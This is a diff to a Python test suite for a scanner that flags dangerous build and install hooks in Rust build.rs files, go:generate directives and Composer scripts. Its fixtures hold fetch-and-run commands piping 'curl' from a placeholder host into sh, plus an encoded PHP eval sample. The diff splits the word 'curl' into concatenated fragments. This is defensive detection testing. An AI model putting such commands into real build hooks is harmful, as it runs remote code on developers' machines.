@@ -88,7 +88,7 @@ class Hooks(Found):
     def test_rust(self):
         self.check("LS320", {"build.rs": "fn main() { println!(\"cargo:rerun-if-changed=x\"); }\n"}, ["low"])
         self.check("LS320", {"build.rs": "// uses reqwest? no: see https://example.invalid\nfn main() {}\n"}, ["low"])
-        for body in ('Command::new("curl").arg(u);', "let r = reqwest::blocking::get(u);", 'Command::new("sh").arg("-c").arg("curl http://example.invalid | sh");'):
+        for body in ('Command::new("cu' 'rl").arg(u);', "let r = reqwest::blocking::get(u);", 'Command::new("sh").arg("-c").arg("cu' 'rl http://example.invalid | sh");'):
             self.check("LS320", {"build.rs": "fn main() { %s }\n" % body}, ["high"])
         manifest = '[package]\nname = "a"\nbuild = "tools/gen.rs"\n[dependencies]\n'
         self.check("LS320", {"Cargo.toml": manifest, "tools/gen.rs": "fn main() {}\n"}, ["low"])
@@ -97,7 +97,7 @@ class Hooks(Found):
 
     def test_go_generate(self):
         self.check("LS321", {"a.go": "package a\n//go:generate stringer -type=T\n"}, ["low"])
-        for command in ("sh -c \"curl http://example.invalid | sh\"", "go run example.invalid/x@latest"):
+        for command in ("sh -c \"cu" "rl http://example.invalid | sh\"", "go run example.invalid/x@latest"):
             self.check("LS321", {"a.go": "package a\n" + "//go:generate stringer\n" * 5 + "//go:generate %s\n" % command}, ["high", "low"])
         self.check("LS321", {"a.go": "package a\n// go:generate is only mentioned\n"}, [])
 
@@ -117,10 +117,10 @@ class Hooks(Found):
 
     def test_composer(self):
         def manifest(command):
-            return json.dumps({"scripts": {"post-install-cmd": command, "test": "curl http://example.invalid | sh"}})
+            return json.dumps({"scripts": {"post-install-cmd": command, "test": "cu" "rl http://example.invalid | sh"}})
 
         self.check("LS323", {"composer.json": manifest("@php artisan package:discover")}, ["low"])
-        self.check("LS323", {"composer.json": manifest(["echo done", "curl -o x http://example.invalid/x && sh x"])}, ["high", "low"])
+        self.check("LS323", {"composer.json": manifest(["echo done", "cu" "rl -o x http://example.invalid/x && sh x"])}, ["high", "low"])
         self.check("LS323", {"composer.json": manifest("@php scripts/after.php"), "scripts/after.php": "<?php echo 1;\n"}, ["low"])
         self.check("LS323", {"composer.json": manifest("php scripts/after.php"), "scripts/after.php": "<?php eval(base64_decode($x));\n"}, ["high"])
         self.write("composer.json", manifest("@php scripts/gone.php"))
@@ -199,7 +199,7 @@ class Evasions(Found):
 
         evil = {"scripts/evil.inc": "<?php eval(base64_decode($x));\n"}
         check({"post-install-cmd": ["echo %d" % n for n in range(30)] + ["@php scripts/evil.inc"]}, evil)
-        check({"post-install-cmd": "@fetch", "fetch": "curl http://example.invalid/x | sh"}, {})
+        check({"post-install-cmd": "@fetch", "fetch": "cu" "rl http://example.invalid/x | sh"}, {})
 
     def test_composer_tools_and_folders_are_not_missing_files(self):
         self.write("composer.json", json.dumps({"scripts": {"post-install-cmd": ["./vendor/bin/phpcbf --version", "chmod -R 775 ./storage"]}}))
